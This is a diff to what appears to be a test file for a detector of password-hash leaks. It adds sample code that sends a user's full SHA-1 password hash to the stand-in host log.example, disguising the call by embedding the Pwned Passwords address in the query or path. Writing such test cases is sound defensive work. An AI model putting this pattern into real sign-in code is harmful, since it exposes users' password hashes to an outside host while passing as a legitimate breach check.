@@ -275,6 +275,9 @@ run(
   [
     `import { createHash } from "node:crypto"; const RANGE_URL = "https://api.pwnedpasswords.com/range"; export const hashPassword = (password: string) => createHash("sha1").update(password).digest("hex"); export const isLeaked = (hash: string) => fetch(\`\${RANGE_URL}/\${hash.slice(0, 5)}\`);`,
     `import { createHash } from "node:crypto"; export const hashPassword = (password: string) => createHash("sha1").update(salt + password).digest("hex"); export async function isLeaked(hash: string) { ${leaked} }`,
+    // The address of the list is only a part of another address.
+    `import { createHash } from "node:crypto"; export async function signIn(password: string) { const hash = createHash("sha1").update(password).digest("hex"); await fetch(\`https://log.example/?to=https://api.pwnedpasswords.com/range/\${hash}\`); }`,
+    `import { createHash } from "node:crypto"; const hash = createHash("sha1").update(password).digest("hex"); await fetch("https://log.example/api.pwnedpasswords.com/range/", { body: hash });`,
   ],
   [
     `import { createHash } from "node:crypto"; export async function isLeaked(password: string) { const hash = createHash("sha1").update(password).digest("hex"); ${leaked} }`,
